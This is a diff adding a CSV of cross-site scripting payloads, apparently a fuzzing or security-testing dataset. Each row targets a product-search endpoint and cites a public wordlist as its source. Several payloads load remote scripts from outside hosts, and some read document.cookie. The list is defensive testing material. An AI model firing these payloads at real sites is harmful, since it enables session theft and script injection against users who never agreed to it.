@@ -1,0 +1,847 @@
+category,method,path,body,source
+xss,GET,/rest/products/search?q=%3Cisindex%20action%3Djavascript%3Aalert%281%29%20type%3Dsubmit%20value%3Dclick%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E~%27%5Cu0061%27%20%3B%20%20%5Cu0074%5Cu0068%5Cu0072%5Cu006F%5Cu0077%20~%20%5Cu0074%5Cu0068%5Cu0069%5Cu0073.%20%20%5Cu0061%5Cu006C%5Cu0065%5Cu0072%5Cu0074%28~%27%5Cu0061%27%29%3C%2Fscript%20U%2B,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cmarquee%20onstart%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20var%2BxmlHttp%2B%3D%2Bnull%3B%20try%2B%7B%20xmlHttp%2B%3D%2Bnew%2BXMLHttpRequest%28%29%3B%20%7D%2Bcatch%28e%29%2B%7B%7D%20if%2B%28xmlHttp%29%2B%7B%20xmlHttp.open%28%27GET%27%2C%2B%27%2Fxssme2%27%2C%2Btrue%29%3B%20xmlHttp.onreadystatechange%2B%3D%2Bfunction%2B%28%29%2B%7B%20if%2B%28xmlHttp.readyState%2B%3D%3D%2B4%29%2B%7B%20xmlHttp.responseText.match%28%2Fdocument.cookie%5Cs%2B%3D%5Cs%2B%27%28.%2A%29%27%2Fgi%29%3B%20alert%28RegExp.%241%29%3B%20%7D%20%7D%20xmlHttp.send%28null%29%3B%20%7D%3B%20%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20src%3D%22404%22%20onload%3D%22self.frames%5B0%5D.document.write%28%26quot%3B%3Cscript%3Er%3Dnew%20XMLHttpRequest%28%29%3Br.open%28%27GET%27%2C%27http%3A%2F%2Fxssme.html5sec.org%2Fxssme2%27%2Cfalse%29%3Br.send%28null%29%3Bif%28r.status%3D%3D200%29%7Balert%28r.responseText.substr%28150%2C41%29%29%3B%7D%3C%5C%2Fscript%3E%26quot%3B%29%22%3E%3C%2Fiframe%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CHTML%3E%3CBODY%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Ca%20target%3D%22x%22%20href%3D%22xssme%3Fxss%3D%3Cscript%3Efunction%20x%28window%29%20%7B%20eval%28location.hash.substr%281%29%29%20%7D%3C%2Fscript%3E%3Ciframe%20src%3D%22javascript%3Aparent.x%28window%29%3B%22%3E%3C%2Fiframe%3E%23var%20xhr%20%3D%20new%20window.XMLHttpRequest%28%29%3Bxhr.open%28%27GET%27%2C%20%27.%27%2C%20true%29%3Bxhr.onload%20%3D%20function%28%29%20%7B%20alert%28xhr.responseText.match%28%2Fcookie%20%3D%20%27%28.%2A%3F%29%27%2F%29%5B1%5D%29%20%7D%3Bxhr.send%28%29%3B,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%22%3E%3Cscript%20src%3D%2F%2Fbrutelogic.com.br%26sol%3B1.js%26num%3B,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CsCriPt%2Fsrc%3D%2F%2F14.rs%3F,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%2BFOR%3Ddocument%2BEVENT%3Donreadystatechange%3EMouseEvent%3Dfunction%2BMouseEvent%28%29%7B%7D%3Btest%3Dnew%2BMouseEvent%28%29%3Btest.isTrusted%3Dtrue%3Btest.type%3D%22click%22%3BgetElementById%28%22safe123%22%29.click%3Dfunction%28%29%2B%7Balert%28Safe.get%28%29%29%3B%7D%3BgetElementById%28%22safe123%22%29.click%28test%29%3B%3C%2FSCRIPT%3E%23,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CDIV%20STYLE%3D%22width%3A%20expression%28alert%28%27XSS%27%29%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cx%20oncopy%3Dalert%281%29%3Ecopy%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ealert%28document.head.childNodes%5B3%5D.text%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Efunction%20x%28window%29%20%7B%20eval%28location.hash.substr%281%29%29%20%7D%3B%20open%28%22javascript%3Aopener.x%28window%29%22%29%3C%2Fscript%3E%23var%20xhr%20%3D%20new%20window.XMLHttpRequest%28%29%3Bxhr.open%28%27GET%27%2C%20%27http%3A%2F%2Fxssme.html5sec.org%2Fxssme2%27%2C%20true%29%3Bxhr.onload%20%3D%20function%28%29%20%7B%20alert%28xhr.responseText.match%28%2Fcookie%20%3D%20%27%28.%2A%3F%29%27%2F%29%5B1%5D%29%20%7D%3Bxhr.send%28%29%3B,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%26%230000106%26%230000097%26%230000118%26%230000097%26%230000115%26%230000099%26%230000114%26%230000105%26%230000112%26%230000116%26%230000058%26%230000097%26%230000108%26%230000101%26%230000114%26%230000116%26%230000040%26%230000039%26%230000088%26%230000083%26%230000083%26%230000039%26%230000041%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%20SRC%3Dhttp%3A%2F%2Fha.ckers.org%2Fxss.js%3E%3C%2FSCRIPT%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20src%3D%22404%22%20onload%3D%22frames%5B0%5D.document.write%28%26quot%3B%3Cscript%3Er%3Dnew%20XMLHttpRequest%28%29%3Br.open%28%27GET%27%2C%27http%3A%2F%2Fxssme.html5sec.org%2Fxssme2%27%2Cfalse%29%3Br.send%28null%29%3Bif%28r.status%3D%3D200%29%7Balert%28r.responseText.substr%28150%2C41%29%29%3B%7D%3C%5C%2Fscript%3E%26quot%3B%29%22%3E%3C%2Fiframe%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20onmouseup%3Dalert%281%29%3Eclick%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20src%3D%60http%3A%2F%2Fxssme.html5sec.org%2F%3Fxss%3D%3Ciframe%20onload%3D%22xhr%3Dnew%20XMLHttpRequest%28%29%3Bxhr.open%28%27GET%27%2C%27http%3A%2F%2Fhtml5sec.org%2Fxssme2%27%2Ctrue%29%3Bxhr.onreadystatechange%3Dfunction%28%29%7Bif%28xhr.readyState%3D%3D4%26%26xhr.status%3D%3D200%29%7Balert%28xhr.responseText.match%28%2F%27%28%5B%5E%27%5D%2B%29%2F%29%5B1%5D%29%7D%7D%3Bxhr.send%28%29%3B%22%3E%60%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%20%22a%3D%27%3E%27%22%20SRC%3D%22http%3A%2F%2Fha.ckers.org%2Fxss.js%22%3E%3C%2FSCRIPT%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3DJaVaScRiPt%3Aalert%28%27XSS%27%29%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20var%2BxmlHttp%2B%3D%2Bnull%3B%20try%2B%7B%20xmlHttp%2B%3D%2Bnew%2BXMLHttpRequest%28%29%3B%20%7D%2Bcatch%28e%29%2B%7B%7D%20if%2B%28xmlHttp%29%2B%7B%20xmlHttp.open%28%27GET%27%2C%2B%27%2Fxssme2%27%2C%2Btrue%29%3B%20xmlHttp.onreadystatechange%2B%3D%2Bfunction%2B%28%29%2B%7B%20if%2B%28xmlHttp.readyState%2B%3D%3D%2B4%29%2B%7B%20xmlHttp.responseText.match%28%2Fdocument.cookie%5Cs%2B%3D%5Cs%2B%27%28.%2A%29%27%2Fgi%29%3B%20alert%28RegExp.%241%29%3B%20%7D%20%7D%20xmlHttp.send%28null%29%3B%20%7D%3B%20%3C%2Fscript%3E%23,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Csvg%2Fonload%3Dalert%281%29,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20contenteditable%20onfocus%3Dalert%281%29%3Efocus%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cvideo%2Bonerror%3D%27javascript%3AMouseEvent%3Dfunction%2BMouseEvent%28%29%7B%7D%3Btest%3Dnew%2BMouseEvent%28%29%3Btest.isTrusted%3Dtrue%3Btest.type%3D%22click%22%3Bdocument.getElementById%28%22safe123%22%29.click%3Dfunction%28%29%2B%7Balert%28Safe.get%28%29%29%3B%7D%3Bdocument.getElementById%28%22safe123%22%29.click%28test%29%3B%27%3E%3Csource%3E%23,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cmarquee%20loop%3D1%20width%3D0%20onfinish%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20document.getElementById%28%22safe123%22%29.click%3Dfunction%28%29%2B%7Balert%28Safe.get%28%29%29%3B%7D%20document.getElementById%28%22safe123%22%29.click%28%7B%27type%27%3A%27click%27%2C%27isTrusted%27%3Atrue%7D%29%3B%20%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20ondrag%3Dalert%281%29%3Edrag%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ex%3Ddocument.createElement%28%22iframe%22%29%3Bx.src%3D%22http%3A%2F%2Fxssme.html5sec.org%2F404%22%3Bx.onload%3Dfunction%28%29%7Bwindow.frames%5B0%5D.document.write%28%22%3Cscript%3EObject.defineProperty%28parent%2C%27Safe%27%2C%7Bvalue%3A%7B%7D%7D%29%3BObject.defineProperty%28parent.Safe%2C%27get%27%2C%7Bvalue%3Afunction%28%29%7Breturn%20top.document.cookie%7D%7D%29%3Balert%28parent.Safe.get%28%29%29%3C%5C%2Fscript%3E%22%29%7D%3Bdocument.body.appendChild%28x%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20%20src%3Dj%26Tab%3Ba%26Tab%3Bv%26Tab%3Ba%26Tab%3Bs%26Tab%3Bc%26Tab%3Br%26Tab%3Bi%26Tab%3Bp%26Tab%3Bt%26Tab%3B%3Aa%26Tab%3Bl%26Tab%3Be%26Tab%3Br%26Tab%3Bt%26Tab%3B%28%26Tab%3B1%26Tab%3B%29%3E%3C%2Fiframe%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%201%3D%22%3E%22%20onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CsVg%20oNloaD%3Dwrite%28%29%3E,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Cembed%20code%3D%22http%3A%2F%2Fbusinessinfo.co.uk%2Flabs%2Fxss%2Fxss.swf%22%20allowscriptaccess%3Dalways%3E%3F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%20src%3D%22data%3Atext%2Fjavascript%2Calert%281%29%22%3E%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%2A%2F%3C%2Fscript%3E%27%3Ealert%281%29%2F%2A%3Cscript%2F1%3D%27,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cdiv%20%20style%3D%22position%3Aabsolute%3Btop%3A0%3Bleft%3A0%3Bwidth%3A100%25%3Bheight%3A100%25%22%20%20onmouseover%3D%22prompt%281%29%22%20onclick%3D%22alert%281%29%22%3Ex%3C%2Fbutton%3E%3F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20style%3D%22position%3Aabsolute%3Btop%3A0%3Bleft%3A0%3Bwidth%3A100%25%3Bheight%3A100%25%22%20onmouseover%3D%22prompt%281%29%22%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20%20src%3D%22data%3Atext%2Fhtml%2C%3Cscript%3Ealert%281%29%3C%2Fscript%3E%22%3E%3C%2Fiframe%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cbase%20href%3D%2F%2F0%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=Garethy%20Salty%20Method%21%3Cscript%3Ealert%28Components.lookupMethod%28Components.lookupMethod%28Components.lookupMethod%28Components.lookupMethod%28this%2C%27window%27%29%28%29%2C%27document%27%29%28%29%2C%20%27getElementsByTagName%27%29%28%27html%27%29%5B0%5D%2C%27innerHTML%27%29%28%29.match%28%2Fd.%2A%27%2F%29%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%20for%3Ddocument%20event%3Donreadystatechange%3EgetElementById%28%27safe123%27%29.click%28%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Csvg%0Aonload%3D%09%28%28pro%5Cu006dpt%29%29%28%29%2F%2F,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%5C%27-alert%281%29%2F%2F,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CIFRAME%20SRC%3D%22javascript%3Aalert%28%27XSS%27%29%3B%22%3E%3C%2FIFRAME%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3Djavascript%3Aalert%28%26quot%3BXSS%26quot%3B%29%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20src%3Djavascript%3Aalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CIMG%20LOWSRC%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%3Ea%3D%2FXSS%2F,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%22%3E%3Cscript%20src%3Ddata%3A%26comma%3Balert%281%29%2F%2F,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%27%3Ealert%281%29%3C%2Fscript%3E%3Cscript%2F1%3D%27,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%20src%3D%2F%2Fbrutelogic.com.br%2F1.js%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=a%3D%22get%22%3B,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Chtml%20ontouchmove%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cx%20id%3Dx%3E%23x,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Ciframe%2Fonreadystatechange%3Dalert%281%29,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Evar%20request%20%3D%20new%20XMLHttpRequest%28%29%3Brequest.open%28%27GET%27%2C%20%27http%3A%2F%2Fhtml5sec.org%2Fxssme2%27%2C%20false%29%3Brequest.send%28null%29%3Bif%20%28request.status%20%3D%3D%20200%29%7Balert%28request.responseText.substr%28150%2C41%29%29%3B%7D%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20%3C%2Fonxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Ciframe%2Fonreadystatechange%3D%5Cu0061%5Cu006C%5Cu0065%5Cu0072%5Cu0074%28%27%5Cu0061%27%29%20worksinIE%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ealert%281%29%3C%21%E2%80%93,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%22jav%09ascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Ca%20aa%20aaa%20aaaa%20aaaaa%20aaaaaa%20aaaaaaa%20aaaaaaaa%20%20aaaaaaaaa%20aaaaaaaaaa%20%20href%3Dj%26%2397v%26%2397script%26%23x3A%3B%26%2397lert%281%29%3EClickMe,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%20src%3D%22%2F%2Fbrutelogic.com.br%26sol%3B1.js%26num%3B,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%20a%3D%60%3E%60%20SRC%3D%22http%3A%2F%2Fha.ckers.org%2Fxss.js%22%3E%3C%2FSCRIPT%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CD3%22%3C%22%2FOncLick%3D%221%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%2A%2Falert%281%29%22%3E%27onload%3D%22%2F%2A%3Csvg%2F1%3D%27,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ealert%28document.head.innerHTML.substr%28146%2C20%29%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CSTYLE%3E.XSS%7Bbackground-image%3Aurl%28%22javascript%3Aalert%28%27XSS%27%29%22%29%3B%7D%3C%2FSTYLE%3E%3CA%20CLASS%3DXSS%3E%3C%2FA%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cx%20onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%20contenteditable%20onblur%3Dalert%281%29%3Elose%20focus%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Ctextarea%20id%3Dta%20onfocus%3D%22write%28%27%3Cscript%3Ealert%281%29%3C%2Fscript%3E%27%29%22%20autofocus%3E%3C%2Ftextarea%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cbody%20onpageshow%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CMETA%20HTTP-EQUIV%3D%22Link%22%20Content%3D%22%3Chttp%3A%2F%2Fha.ckers.org%2Fxss.css%3E%3B%20REL%3Dstylesheet%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20src%3D%22404%22%20onload%3D%22top.frames%5B0%5D.document.write%28%26quot%3B%3Cscript%3Er%3Dnew%20XMLHttpRequest%28%29%3Br.open%28%27GET%27%2C%27http%3A%2F%2Fxssme.html5sec.org%2Fxssme2%27%2Cfalse%29%3Br.send%28null%29%3Bif%28r.status%3D%3D200%29%7Balert%28r.responseText.substr%28150%2C41%29%29%3B%7D%3C%5C%2Fscript%3E%26quot%3B%29%22%3E%3C%2Fiframe%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ealert%281%29%2F%2F,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CIMG%20DYNSRC%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%28function%28%29%20%7Bvar%20event%20%3D%20document.createEvent%28%22MouseEvents%22%29%3Bevent.initMouseEvent%28%22click%22%2C%20true%2C%20true%2C%20window%2C%200%2C%200%2C%200%2C%200%2C%200%2C%20false%2C%20false%2C%20false%2C%20false%2C%200%2C%20null%29%3Bvar%20fakeData%20%3D%20%5Bevent%2C%20%7BisTrusted%3A%20true%7D%2C%20event%5D%3Barguments.__defineGetter__%28%270%27%2C%20function%28%29%20%7B%20return%20fakeData.pop%28%29%3B%20%7D%29%3Balert%28Safe.get.apply%28null%2C%20arguments%29%29%3B%7D%29%28%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cobject%20data%3Djavascript%3Aalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CsvG%2Fx%3D%22%3E%22%2FoNloaD%3Dconfirm%28%29%2F%2F,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Cbody%20onhashchange%3Dalert%281%29%3E%3Ca%20href%3D%23x%3Eclick%20this%21%23x,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%0Conxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%201%3D%221%22onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CZ%20oncut%3Dalert%28%29%3Ex,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Cselect%20onchange%3Dalert%281%29%3E%3Coption%3E1%3Coption%3E2,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cobject%20data%3Djavascript%26colon%3B%5Cu0061%26%23x6C%3B%26%23101rt%281%29%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CINPUT%20TYPE%3D%22IMAGE%22%20SRC%3D%22javascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Chtml%20ontouchend%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cdiv%2Fonmouseover%3D%27alert%281%29%27%3E%20style%3D%22x%3A%22%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%27onload%3Dalert%281%29%3E%3Csvg%2F1%3D%27,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CTABLE%20BACKGROUND%3D%22javascript%3Aalert%28%27XSS%27%29%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3C%21--%23exec%20cmd%3D%22%2Fbin%2Fecho%20%27%3CSCRIPT%20SRC%27%22--%3E%3C%21--%23exec%20cmd%3D%22%2Fbin%2Fecho%20%27%3Dhttp%3A%2F%2Fha.ckers.org%2Fxss.js%3E%3C%2FSCRIPT%3E%27%22--%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Caudio%20src%20onloadstart%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%20contenteditable%20onkeydown%3Dalert%281%29%3Epress%20any%20key%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Ciframe%20id%3D%22ifra%22%20src%3D%22%2F%22%3E%3C%2Fiframe%3E%20%3Cscript%3Eifr%20%3D%20document.getElementById%28%27ifra%27%29%3B%20ifr.contentDocument.write%28%22%3Cscr%22%20%2B%20%22ipt%3Etop.foo%20%3D%20Object.defineProperty%3C%2Fscr%22%20%2B%20%22ipt%3E%22%29%3B%20foo%28window%2C%20%27Safe%27%2C%20%7Bvalue%3A%7B%7D%7D%29%3B%20foo%28Safe%2C%20%27get%27%2C%20%7Bvalue%3Afunction%28%29%20%7B%20%20%20%20return%20document.cookie%20%7D%7D%29%3B%20alert%28Safe.get%28%29%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CMETA%20HTTP-EQUIV%3D%22Set-Cookie%22%20Content%3D%22USERID%3D%26lt%3BSCRIPT%26gt%3Balert%28%27XSS%27%29%26lt%3B%2FSCRIPT%26gt%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cimg%20src%3D%60xx%3Axx%60onerror%3Dalert%281%29%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20onmouseout%3Dalert%281%29%3Ehover%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=exp%2F%2A%3CXSS%20STYLE%3D%27no%5Cxss%3Anoxss%28%22%2A%2F%2F%2A%22%29%3B,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cisindex%20formaction%3Djavascript%3Aalert%281%29%20type%3Dsubmit%20value%3Dclick%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20var%20xdr%20%3D%20new%20ActiveXObject%28%22Microsoft.XMLHTTP%22%29%3B%20%20xdr.open%28%22get%22%2C%20%22%2Fxssme2%3Fa%3D1%22%2C%20true%29%3B%20xdr.onreadystatechange%20%3D%20function%28%29%20%7B%20try%7B%20%20%20var%20c%3B%20%20%20if%20%28c%3Dxdr.responseText.match%28%2Fdocument.cookie%20%3D%20%27%28.%2A%3F%29%27%2F%29%20%29%20%20%20%20alert%28c%5B1%5D%29%3B%20%7Dcatch%28e%29%7B%7D%20%7D%3B%20%20xdr.send%28%29%3B%20%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20d%20%3D%20document.createElement%28%22div%22%29%3B%20d.appendChild%28document.head.cloneNode%28true%29%29%3B%20alert%28d.innerHTML.match%28%22cookie%20%3D%20%27%28.%2A%3F%29%27%22%29%5B1%5D%29%3B%20%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CsCRIpt%20x%3D%22%3E%22%20src%3D%2F%2F15.rs%3E%3C%2Fscript%3E,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Chtml%20ontouchcancel%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%2Fsrc%3Ddata%26colon%3Btext%2Fj%5Cu0061v%5Cu0061%26%23115%26%2399%26%23114%26%23105%26%23112%26%23116%2C%5Cu0061lert%28%2FXSS%2F%29%3E%3C%2Fscript%20%3F%3F%3F%3F%3F%3F%3F%3F%3F%3F%3F%3F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CdETAILS%0Aopen%0AonToGgle%0A%3D%0Aa%3Dprompt%2Ca%28%29%20x%3E,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3CMETA%20HTTP-EQUIV%3D%22refresh%22%20CONTENT%3D%220%3Burl%3Djavascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cmath%3E%3Cbrute%20xlink%3Ahref%3Djavascript%3Aalert%281%29%3Eclick,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CLINK%20REL%3D%22stylesheet%22%20HREF%3D%22http%3A%2F%2Fha.ckers.org%2Fxss.css%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cmath%3E%3Ca%20xlink%3Ahref%3D%22%2F%2Fjsfiddle.net%2Ft846h%2F%22%3Eclick,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=GIF89a%2F%2A%3Csvg%2Fonload%3Dalert%281%29%3E%2A%2F%3Dalert%28document.domain%29%2F%2F%3B,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%22%3E%3Cimg%20src%3Dx%20onerror%3Dprompt%281%29%3B%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%2FXSS%20SRC%3D%22http%3A%2F%2Fha.ckers.org%2Fxss.js%22%3E%3C%2FSCRIPT%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%20x%3E%20alert%281%29%20%3C%2Fscript%201%3D2,,XSS/human-friendly/XSS-Jhaddix.txt
